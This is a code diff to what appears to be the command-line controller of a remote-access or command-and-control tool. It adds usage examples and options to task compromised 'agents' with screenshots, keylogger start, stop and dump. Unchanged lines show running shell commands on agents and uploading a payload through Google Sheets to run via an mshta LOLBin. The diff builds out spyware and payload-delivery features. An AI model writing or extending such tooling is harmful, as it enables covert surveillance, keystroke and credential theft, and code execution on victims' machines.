@@ -455,6 +455,18 @@ Examples:
   # Task agent to run shell command
   python cli.py task a1b2c3d4 shell "whoami"
 
+  # Task agent to capture screenshot
+  python cli.py task a1b2c3d4 screenshot screenshot.png
+
+  # Task agent to start keylogger
+  python cli.py task a1b2c3d4 keylog_start
+
+  # Task agent to stop keylogger
+  python cli.py task a1b2c3d4 keylog_stop
+
+  # Task agent to dump captured keystrokes
+  python cli.py task a1b2c3d4 keylog_dump
+
   # Upload payload via Google Sheets (then execute via LOLBin)
   python cli.py upload-payload a1b2c3d4 payload.exe --method mshta
 
@@ -484,7 +496,7 @@ Examples:
     # task command
     task_parser = subparsers.add_parser('task', help='Create task for agent')
     task_parser.add_argument('agent_id', help='Agent ID (can be partial)')
-    task_parser.add_argument('cmd', help='Command (download, shell, sysinfo, ls, pwd)')
+    task_parser.add_argument('cmd', help='Command (download, shell, sysinfo, ls, pwd, screenshot, keylog_start, keylog_stop, keylog_dump)')
     task_parser.add_argument('args', nargs='?', default='', help='Command arguments')
 
     # retrieve command
